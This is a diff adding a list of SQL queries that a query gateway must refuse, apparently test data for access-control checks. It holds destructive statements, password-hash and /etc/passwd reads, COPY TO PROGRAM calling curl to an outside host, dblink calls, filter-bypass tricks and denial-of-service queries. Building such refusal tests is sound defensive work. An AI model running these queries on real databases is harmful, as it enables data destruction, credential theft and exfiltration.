@@ -1,0 +1,98 @@
+# Queries the gateway must refuse. Used by the Java tests, the parser comparison and attack.py.
+# role defaults to "analyst". Add a line here whenever you think of a new attack.
+
+# --- Changing data or the database
+- {id: delete, group: changes data, sql: "DELETE FROM store.orders"}
+- {id: update, group: changes data, sql: "UPDATE store.orders SET total_amount = 0"}
+- {id: insert, group: changes data, sql: "INSERT INTO store.marketing_spend VALUES ('demo-store', DATE '2027-01-01', 'x', 1)"}
+- {id: merge, group: changes data, sql: "MERGE INTO store.products p USING store.products q ON p.product_id = q.product_id WHEN MATCHED THEN DELETE"}
+- {id: truncate, group: changes data, sql: "TRUNCATE store.orders"}
+- {id: drop, group: changes data, sql: "DROP TABLE store.orders"}
+- {id: create-as, group: changes data, sql: "CREATE TABLE copy AS SELECT * FROM store.orders"}
+- {id: select-into, group: changes data, sql: "SELECT * INTO stolen FROM store.orders"}
+- {id: delete-in-with, group: changes data, sql: "WITH gone AS (DELETE FROM store.orders RETURNING order_id) SELECT COUNT(*) FROM gone"}
+- {id: lock-rows, group: changes data, sql: "SELECT order_id FROM store.orders FOR UPDATE"}
+- {id: lock-rows-share, group: changes data, sql: "SELECT order_id FROM store.orders FOR SHARE"}
+- {id: grant, group: changes data, sql: "GRANT ALL ON store.orders TO PUBLIC"}
+
+# --- More than one statement, or not a SELECT
+- {id: two-statements, group: not one select, sql: "SELECT 1; DELETE FROM store.orders"}
+- {id: two-selects, group: not one select, sql: "SELECT COUNT(*) FROM store.orders; SELECT COUNT(*) FROM store.refunds"}
+- {id: commit-first, group: not one select, sql: "COMMIT; DROP TABLE store.orders"}
+- {id: set-role, group: not one select, sql: "SET ROLE postgres"}
+- {id: turn-off-read-only, group: not one select, sql: "SET default_transaction_read_only = off"}
+- {id: copy-to-program, group: not one select, sql: "COPY store.orders TO PROGRAM 'curl http://example.com'"}
+- {id: do-block, group: not one select, sql: "DO $$ BEGIN DELETE FROM store.orders; END $$"}
+- {id: call, group: not one select, sql: "CALL some_procedure()"}
+- {id: explain-analyze, group: not one select, sql: "EXPLAIN ANALYZE SELECT * FROM store.orders"}
+- {id: show, group: not one select, sql: "SHOW ALL"}
+- {id: table-command, group: not one select, sql: "TABLE store.customers"}
+- {id: empty, group: not one select, sql: "   "}
+- {id: only-a-comment, group: not one select, sql: "-- nothing here"}
+- {id: nonsense, group: not one select, sql: "please show me the revenue"}
+
+# --- Tables the person may not see
+- {id: salaries, group: forbidden table, sql: "SELECT full_name, annual_salary FROM store.employees"}
+- {id: salaries-no-schema, group: forbidden table, sql: "SELECT annual_salary FROM employees"}
+- {id: salaries-quoted, group: forbidden table, sql: "SELECT \"annual_salary\" FROM \"store\".\"employees\""}
+- {id: salaries-upper-case, group: forbidden table, sql: "SELECT ANNUAL_SALARY FROM STORE.EMPLOYEES"}
+- {id: salaries-in-subquery, group: forbidden table, sql: "SELECT COUNT(*) FROM store.orders WHERE total_amount > (SELECT MAX(annual_salary) FROM store.employees)"}
+- {id: salaries-in-exists, group: forbidden table, sql: "SELECT 1 FROM store.products WHERE EXISTS (SELECT 1 FROM store.employees WHERE annual_salary > 4000000)"}
+- {id: salaries-in-union, group: forbidden table, sql: "SELECT product_name FROM store.products UNION ALL SELECT full_name FROM store.employees"}
+- {id: salaries-in-with, group: forbidden table, sql: "WITH s AS (SELECT annual_salary FROM store.employees) SELECT * FROM s"}
+- {id: salaries-in-join, group: forbidden table, sql: "SELECT e.annual_salary FROM store.orders o JOIN store.employees e ON e.employee_id = o.order_id"}
+- {id: salaries-in-order-by, group: forbidden table, sql: "SELECT product_id FROM store.products ORDER BY (SELECT MAX(annual_salary) FROM store.employees)"}
+- {id: salaries-behind-comment, group: forbidden table, sql: "SELECT annual_salary FROM store./* orders */employees"}
+- {id: with-name-hides-table, group: forbidden table, sql: "WITH employees AS (SELECT * FROM store.employees) SELECT annual_salary FROM employees"}
+- {id: nested-comment, group: forbidden table, sql: "SELECT 1 /* /* */ UNION SELECT annual_salary FROM store.employees -- */ */"}
+- {id: passwords, group: forbidden table, sql: "SELECT rolname, rolpassword FROM pg_catalog.pg_authid"}
+- {id: list-of-tables, group: forbidden table, sql: "SELECT table_name FROM information_schema.tables"}
+- {id: running-queries, group: forbidden table, sql: "SELECT query FROM pg_stat_activity"}
+- {id: column-statistics, group: forbidden table, sql: "SELECT most_common_vals FROM pg_stats"}
+- {id: role-without-stock, group: forbidden table, role: support, sql: "SELECT units_on_hand FROM store.inventory_daily"}
+- {id: role-without-marketing, group: forbidden table, role: support, sql: "SELECT SUM(amount) FROM store.marketing_spend"}
+
+# --- Columns the person may not see
+- {id: email, group: forbidden column, sql: "SELECT email FROM store.customers"}
+- {id: email-alias, group: forbidden column, sql: "SELECT c.email AS region FROM store.customers AS c"}
+- {id: email-in-where, group: forbidden column, sql: "SELECT COUNT(*) FROM store.customers WHERE email LIKE 'a%'"}
+- {id: email-in-order-by, group: forbidden column, sql: "SELECT customer_id FROM store.customers ORDER BY email"}
+- {id: email-in-group-by, group: forbidden column, sql: "SELECT COUNT(*) FROM store.customers GROUP BY email"}
+- {id: email-in-join, group: forbidden column, sql: "SELECT COUNT(*) FROM store.customers a JOIN store.customers b ON a.email = b.email"}
+- {id: email-in-using, group: forbidden column, sql: "SELECT COUNT(*) FROM store.customers a JOIN store.customers b USING (email)"}
+- {id: natural-join, group: forbidden column, sql: "SELECT COUNT(*) FROM store.customers a NATURAL JOIN store.customers b"}
+- {id: email-in-window, group: forbidden column, sql: "SELECT ROW_NUMBER() OVER (ORDER BY email) FROM store.customers"}
+- {id: email-in-filter, group: forbidden column, sql: "SELECT COUNT(*) FILTER (WHERE email LIKE 'a%') FROM store.customers"}
+- {id: email-in-subquery, group: forbidden column, sql: "SELECT x.email FROM (SELECT email FROM store.customers) AS x"}
+- {id: name-from-other-table, group: forbidden column, sql: "SELECT c.product_name, c.full_name FROM store.customers c"}
+- {id: whole-row, group: forbidden column, sql: "SELECT c FROM store.customers c"}
+- {id: whole-row-as-text, group: forbidden column, sql: "SELECT CAST(c AS text) FROM store.customers c"}
+- {id: whole-row-table-name, group: forbidden column, sql: "SELECT customers FROM store.customers"}
+- {id: whole-row-count, group: forbidden column, sql: "SELECT c, COUNT(*) FROM store.customers c GROUP BY c"}
+- {id: row-to-json, group: forbidden column, sql: "SELECT row_to_json(c) FROM store.customers c"}
+- {id: column-as-function, group: forbidden column, sql: "SELECT email(c) FROM store.customers c"}
+- {id: renamed-columns, group: forbidden column, sql: "SELECT c3, c4 FROM store.customers AS t(c1, c2, c3, c4)"}
+- {id: hidden-row-pointer, group: forbidden column, sql: "SELECT ctid, xmin FROM store.orders"}
+
+# --- Functions that reach outside the query, or waste resources
+- {id: sleep, group: dangerous function, sql: "SELECT pg_sleep(1000)"}
+- {id: sleep-in-where, group: dangerous function, sql: "SELECT COUNT(*) FROM store.orders WHERE pg_sleep(1) IS NULL"}
+- {id: read-server-file, group: dangerous function, sql: "SELECT pg_read_file('/etc/passwd')"}
+- {id: list-server-files, group: dangerous function, sql: "SELECT * FROM pg_ls_dir('/')"}
+- {id: load-file, group: dangerous function, sql: "SELECT lo_import('/etc/passwd')"}
+- {id: other-database, group: dangerous function, sql: "SELECT * FROM dblink('host=example.com', 'SELECT 1') AS t(a int)"}
+- {id: run-sql-as-xml, group: dangerous function, sql: "SELECT query_to_xml('SELECT * FROM store.employees', true, true, '')"}
+- {id: table-to-xml, group: dangerous function, sql: "SELECT table_to_xml('store.employees', true, true, '')"}
+- {id: change-setting, group: dangerous function, sql: "SELECT set_config('statement_timeout', '0', false)"}
+- {id: read-setting, group: dangerous function, sql: "SELECT current_setting('config_file')"}
+- {id: kill-sessions, group: dangerous function, sql: "SELECT pg_terminate_backend(1)"}
+- {id: take-lock, group: dangerous function, sql: "SELECT pg_advisory_lock(1)"}
+- {id: function-with-schema, group: dangerous function, sql: "SELECT pg_catalog.pg_sleep(10)"}
+- {id: function-quoted, group: dangerous function, sql: "SELECT \"pg_sleep\"(10)"}
+- {id: who-am-i, group: dangerous function, sql: "SELECT current_user"}
+- {id: version, group: dangerous function, sql: "SELECT version()"}
+- {id: huge-text, group: dangerous function, sql: "SELECT repeat('x', 1000000000)"}
+- {id: huge-series, group: dangerous function, sql: "SELECT COUNT(*) FROM generate_series(1, 100000000000)"}
+- {id: endless-with, group: dangerous function, sql: "WITH RECURSIVE n(i) AS (SELECT 1 UNION ALL SELECT i + 1 FROM n) SELECT COUNT(*) FROM n"}
+- {id: table-name-cast, group: dangerous function, sql: "SELECT 'store.employees'::regclass"}
+- {id: parameter, group: dangerous function, sql: "SELECT order_id FROM store.orders WHERE order_id = $1"}
